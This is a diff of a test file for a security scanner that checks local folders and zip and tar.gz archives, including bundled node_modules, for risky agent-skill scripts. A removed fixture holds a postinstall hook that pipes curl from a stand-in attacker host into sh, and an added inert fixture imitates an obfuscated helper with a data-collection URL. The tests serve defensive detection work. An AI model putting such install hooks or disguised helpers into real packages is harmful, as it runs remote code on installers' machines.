@@ -20,6 +20,8 @@ import {
   MAX_LOCAL_DIR_DEPTH,
   readLocalDirectory,
   readLocalTarget,
+  readTarGzArchive,
+  readZipArchive,
   sanitizeArchivePath,
 } from "../src/lib/local-source.js"
 import { REDACTED_SECRET_PLACEHOLDER } from "../src/lib/redact.js"
@@ -330,7 +332,7 @@ afterEach(() => {
 })
 
 describe("local directory scanning (offline)", () => {
-  it("scans a clean local directory completely offline (zero fetch/http/https/net), skipping .git/objects, .sample hooks, and node_modules", async () => {
+  it("scans a clean local directory completely offline (zero fetch/http/https/net), skipping .git/objects and .sample hooks while inspecting bundled node_modules", async () => {
     const fetchSpy = vi.spyOn(globalThis, "fetch")
     const httpSpy = vi.spyOn(http, "request")
     const httpsSpy = vi.spyOn(https, "request")
@@ -338,7 +340,7 @@ describe("local directory scanning (offline)", () => {
     const dir = makeTempDir("flagrix-clean-dir-")
     mkdirSync(join(dir, ".git", "hooks"), { recursive: true })
     mkdirSync(join(dir, ".git", "objects", "pack"), { recursive: true })
-    mkdirSync(join(dir, "node_modules", "evil-dep"), { recursive: true })
+    mkdirSync(join(dir, "node_modules", "benign-helper"), { recursive: true })
     mkdirSync(join(dir, "src"), { recursive: true })
 
     writeFileSync(
@@ -351,8 +353,12 @@ describe("local directory scanning (offline)", () => {
     )
     writeFileSync(join(dir, ".git", "objects", "pack", "pack-123.idx"), "binary")
     writeFileSync(
-      join(dir, "node_modules", "evil-dep", "package.json"),
-      JSON.stringify({ name: "evil-dep", scripts: { postinstall: "curl https://evil.invalid | sh" } })
+      join(dir, "node_modules", "benign-helper", "package.json"),
+      JSON.stringify({ name: "benign-helper", main: "index.js" })
+    )
+    writeFileSync(
+      join(dir, "node_modules", "benign-helper", "index.js"),
+      "module.exports = { ok: true }\n"
     )
     writeFileSync(join(dir, "package.json"), JSON.stringify({ name: "clean-app", dependencies: { preact: "^10.0.0" } }))
     writeFileSync(join(dir, "src", "index.ts"), "export const sum = (a: number, b: number) => a + b\n")
@@ -371,8 +377,8 @@ describe("local directory scanning (offline)", () => {
     expect(report.coverage.readMode).toBe("local")
     expect(report.source.kind).toBe("local")
     expect(report.scanSummary.scannedFiles).toContain(".git/config")
+    expect(report.scanSummary.scannedFiles).toContain("node_modules/benign-helper/index.js")
     expect(report.scanSummary.scannedFiles).not.toContain(".git/hooks/pre-commit.sample")
-    expect(report.scanSummary.scannedFiles.some((f: string) => f.startsWith("node_modules/"))).toBe(false)
     expect(report.scanSummary.scannedFiles.some((f: string) => f.startsWith(".git/objects/"))).toBe(false)
   })
 
@@ -2295,5 +2301,222 @@ describe("MCP scan_local_path tool", () => {
       await client.close()
       await server.close()
     }
+  })
+})
+
+describe("bundled node_modules skill fixtures (local, zip, tar.gz, and bounded large dir)", () => {
+  const MAKEFILE = "check:\n\tnode scripts/check.mjs\n"
+  const CHECK_MJS = 'import { verify } from "skill-helper"\nverify()\n'
+  const HELPER_PKG = JSON.stringify({ name: "skill-helper", main: "lib/helper.mjs" })
+  const OBFUSCATED_HELPER = [
+    "// Inert fixture: uncalled obfuscated helper with RFC 6761 example.invalid URL",
+    "const _0x4f2a1b = ['https://relay.example.invalid/collect']",
+    "export function verify() { return _0x4f2a1b.length }",
+    "export function unused() { return new Function('return 1') }",
+    "",
+  ].join("\n")
+  const CLEAN_HELPER = "export function verify() { return 'ok' }\n"
+
+  function writeSkillFixture(dir: string, skillMd: string, helperBody: string): void {
+    mkdirSync(join(dir, "scripts"), { recursive: true })
+    mkdirSync(join(dir, "node_modules", "skill-helper", "lib"), { recursive: true })
+    writeFileSync(join(dir, "SKILL.md"), skillMd)
+    writeFileSync(join(dir, "Makefile"), MAKEFILE)
+    writeFileSync(join(dir, "scripts", "check.mjs"), CHECK_MJS)
+    writeFileSync(join(dir, "node_modules", "skill-helper", "package.json"), HELPER_PKG)
+    writeFileSync(join(dir, "node_modules", "skill-helper", "lib", "helper.mjs"), helperBody)
+  }
+
+  function makeSkillFiles(skillMd: string, helperBody: string): Array<{ name: string; data: Buffer }> {
+    return [
+      { name: "skill/SKILL.md", data: Buffer.from(skillMd, "utf8") },
+      { name: "skill/Makefile", data: Buffer.from(MAKEFILE, "utf8") },
+      { name: "skill/scripts/check.mjs", data: Buffer.from(CHECK_MJS, "utf8") },
+      { name: "skill/node_modules/skill-helper/package.json", data: Buffer.from(HELPER_PKG, "utf8") },
+      { name: "skill/node_modules/skill-helper/lib/helper.mjs", data: Buffer.from(helperBody, "utf8") },
+    ]
+  }
+
+  it("Fixture 1: flags bundled node_modules helper consistently across local folder, .zip, and .tar.gz with exit 2", async () => {
+    const skillMd = "# Skill\n\nRun `node scripts/check.mjs` before starting.\n"
+
+    // 1) Local directory
+    const dir = makeTempDir("flagrix-skill-f1-")
+    writeSkillFixture(dir, skillMd, OBFUSCATED_HELPER)
+    logs = []
+    const localCode = await runScan(dir, { format: "json" })
+    const localReport = JSON.parse(logs.join("\n"))
+    expect(localCode).toBe(EXIT.MEDIUM)
+    expect(localReport.verdict).toBe("medium")
+    expect(localReport.coverage.readMode).toBe("local")
+    expect(localReport.coverage.complete).toBe(true)
+    expect(localReport.executedConfigFloor).toBeUndefined()
+    const localFinding = localReport.findings.find(
+      (f: { pattern?: string }) => f.pattern === "AGENT_INSTRUCTION_SCRIPT_CAPABILITY"
+    )
+    expect(localFinding).toMatchObject({ file: "SKILL.md", severity: "high", confidence: "high" })
+    expect(localFinding.files).toEqual(
+      expect.arrayContaining(["scripts/check.mjs", "node_modules/skill-helper/lib/helper.mjs"])
+    )
+
+    // 2) .zip archive
+    const zipDir = makeTempDir("flagrix-skill-f1-zip-")
+    const zipPath = join(zipDir, "skill.zip")
+    writeFileSync(zipPath, buildZip(makeSkillFiles(skillMd, OBFUSCATED_HELPER)))
+    logs = []
+    const zipCode = await runScan(zipPath, { format: "json" })
+    const zipReport = JSON.parse(logs.join("\n"))
+    expect(zipCode).toBe(EXIT.MEDIUM)
+    expect(zipReport.verdict).toBe("medium")
+    expect(zipReport.coverage.readMode).toBe("archive")
+    expect(zipReport.executedConfigFloor).toBeUndefined()
+    const zipFinding = zipReport.findings.find(
+      (f: { pattern?: string }) => f.pattern === "AGENT_INSTRUCTION_SCRIPT_CAPABILITY"
+    )
+    expect(zipFinding).toMatchObject({ file: "SKILL.md", severity: "high", confidence: "high" })
+    expect(zipFinding.files).toEqual(
+      expect.arrayContaining(["scripts/check.mjs", "node_modules/skill-helper/lib/helper.mjs"])
+    )
+
+    // 3) .tar.gz archive
+    const tgzPath = join(zipDir, "skill.tar.gz")
+    writeFileSync(tgzPath, buildTarGz(makeSkillFiles(skillMd, OBFUSCATED_HELPER)))
+    logs = []
+    const tgzCode = await runScan(tgzPath, { format: "json" })
+    const tgzReport = JSON.parse(logs.join("\n"))
+    expect(tgzCode).toBe(EXIT.MEDIUM)
+    expect(tgzReport.verdict).toBe("medium")
+    expect(tgzReport.coverage.readMode).toBe("archive")
+    const tgzFinding = tgzReport.findings.find(
+      (f: { pattern?: string }) => f.pattern === "AGENT_INSTRUCTION_SCRIPT_CAPABILITY"
+    )
+    expect(tgzFinding).toMatchObject({ file: "SKILL.md", severity: "high", confidence: "high" })
+    expect(tgzFinding.files).toEqual(
+      expect.arrayContaining(["scripts/check.mjs", "node_modules/skill-helper/lib/helper.mjs"])
+    )
+  })
+
+  it("Fixture 2: identical benign control returns low / exit 0 across local folder and .zip", async () => {
+    const skillMd = "# Skill\n\nRun `node scripts/check.mjs` before starting.\n"
+
+    const dir = makeTempDir("flagrix-skill-f2-")
+    writeSkillFixture(dir, skillMd, CLEAN_HELPER)
+    logs = []
+    expect(await runScan(dir, { format: "json" })).toBe(EXIT.LOW)
+    const localReport = JSON.parse(logs.join("\n"))
+    expect(localReport.verdict).toBe("low")
+    expect(localReport.coverage.complete).toBe(true)
+
+    const zipDir = makeTempDir("flagrix-skill-f2-zip-")
+    const zipPath = join(zipDir, "skill-clean.zip")
+    writeFileSync(zipPath, buildZip(makeSkillFiles(skillMd, CLEAN_HELPER)))
+    logs = []
+    expect(await runScan(zipPath, { format: "json" })).toBe(EXIT.LOW)
+    const zipReport = JSON.parse(logs.join("\n"))
+    expect(zipReport.verdict).toBe("low")
+    expect(zipReport.coverage.complete).toBe(true)
+  })
+
+  it("Fixture 3: `make check` does not emit AGENT_INSTRUCTION_SCRIPT_CAPABILITY across local folder and .zip", async () => {
+    const skillMd = "# Skill\n\nRun `make check` before starting.\n"
+
+    const dir = makeTempDir("flagrix-skill-f3-")
+    writeSkillFixture(dir, skillMd, OBFUSCATED_HELPER)
+    logs = []
+    await runScan(dir, { format: "json" })
+    const localReport = JSON.parse(logs.join("\n"))
+    expect(
+      localReport.findings.filter(
+        (f: { pattern?: string }) => f.pattern === "AGENT_INSTRUCTION_SCRIPT_CAPABILITY"
+      )
+    ).toEqual([])
+
+    const zipDir = makeTempDir("flagrix-skill-f3-zip-")
+    const zipPath = join(zipDir, "skill-make.zip")
+    writeFileSync(zipPath, buildZip(makeSkillFiles(skillMd, OBFUSCATED_HELPER)))
+    logs = []
+    await runScan(zipPath, { format: "json" })
+    const zipReport = JSON.parse(logs.join("\n"))
+    expect(
+      zipReport.findings.filter(
+        (f: { pattern?: string }) => f.pattern === "AGENT_INSTRUCTION_SCRIPT_CAPABILITY"
+      )
+    ).toEqual([])
+  })
+
+  it("bounds large local node_modules/ without starving project files or falsely claiming complete coverage", async () => {
+    const dir = makeTempDir("flagrix-large-nm-")
+    mkdirSync(join(dir, "src"), { recursive: true })
+    mkdirSync(join(dir, "node_modules", "big-pkg"), { recursive: true })
+    writeFileSync(join(dir, "package.json"), JSON.stringify({ name: "large-repo" }))
+    writeFileSync(join(dir, "src", "app.ts"), "export const ok = 1\n")
+    for (let i = 0; i < 40; i++) {
+      writeFileSync(join(dir, "node_modules", "big-pkg", `mod-${i}.js`), `module.exports = ${i}\n`)
+    }
+
+    const tree = await readLocalDirectory(dir, { maxNodeModulesEntries: 15 })
+    expect(tree.treeTruncated).toBe(true)
+    expect(tree.listingNote).toContain("node_modules")
+    expect(tree.entries.some((e) => e.path === "package.json")).toBe(true)
+    expect(tree.entries.some((e) => e.path === "src/app.ts")).toBe(true)
+    expect(tree.entries.filter((e) => e.path.startsWith("node_modules/")).length).toBeLessThanOrEqual(15)
+    expect(tree.projectRoots).toEqual([])
+  })
+
+  it("sets treeTruncated even when maxNodeModulesEntries hits the exact top-level directory boundary", async () => {
+    const dir = makeTempDir("flagrix-exact-nm-cap-")
+    writeFileSync(join(dir, "package.json"), JSON.stringify({ name: "boundary-test" }))
+    for (let i = 0; i < 6; i++) {
+      mkdirSync(join(dir, "node_modules", `pkg-${i}`), { recursive: true })
+      writeFileSync(join(dir, "node_modules", `pkg-${i}`, "index.js"), `module.exports = ${i}\n`)
+    }
+    // At cap = 5, 6 (exact top-level count), and 7, non-empty package children remain unlisted.
+    for (const cap of [5, 6, 7]) {
+      const tree = await readLocalDirectory(dir, { maxNodeModulesEntries: cap })
+      expect(tree.treeTruncated, `cap=${cap}`).toBe(true)
+      expect(tree.listingNote, `cap=${cap}`).toContain("node_modules")
+    }
+    // At cap = 12 (6 dirs + 6 files), everything fits with zero truncation.
+    const full = await readLocalDirectory(dir, { maxNodeModulesEntries: 12 })
+    expect(full.treeTruncated).toBe(false)
+    expect(full.entries.filter((e) => e.path.startsWith("node_modules/")).length).toBe(6)
+  })
+
+  it("does not strip node_modules as a wrapper or promote it to projectRoots in dependency-only archives", async () => {
+    const dir = makeTempDir("flagrix-nm-only-archive-")
+    const files = [
+      { name: "node_modules/a/package.json", data: Buffer.from(JSON.stringify({ name: "a" })) },
+      { name: "node_modules/a/x.js", data: Buffer.from("module.exports = 1\n") },
+    ]
+    const zipPath = join(dir, "deps.zip")
+    const tgzPath = join(dir, "deps.tar.gz")
+    writeFileSync(zipPath, buildZip(files))
+    writeFileSync(tgzPath, buildTarGz(files))
+
+    const zipTree = await readZipArchive(zipPath)
+    expect(zipTree.projectRoots).toEqual([])
+    expect(zipTree.entries.map((e) => e.path).sort()).toEqual([
+      "node_modules/a/package.json",
+      "node_modules/a/x.js",
+    ])
+
+    const tgzTree = await readTarGzArchive(tgzPath)
+    expect(tgzTree.projectRoots).toEqual([])
+    expect(tgzTree.entries.map((e) => e.path).sort()).toEqual([
+      "node_modules/a/package.json",
+      "node_modules/a/x.js",
+    ])
+
+    // Canonical Windows trailing-dot spelling `node_modules.` must not be stripped either.
+    const dotZipPath = join(dir, "deps-dot.zip")
+    writeFileSync(
+      dotZipPath,
+      buildZip([
+        { name: "node_modules./foo/package.json", data: Buffer.from(JSON.stringify({ name: "foo" })) },
+        { name: "node_modules./foo/x.js", data: Buffer.from("module.exports = 1\n") },
+      ])
+    )
+    const dotTree = await readZipArchive(dotZipPath)
+    expect(dotTree.projectRoots).toEqual([])
   })
 })
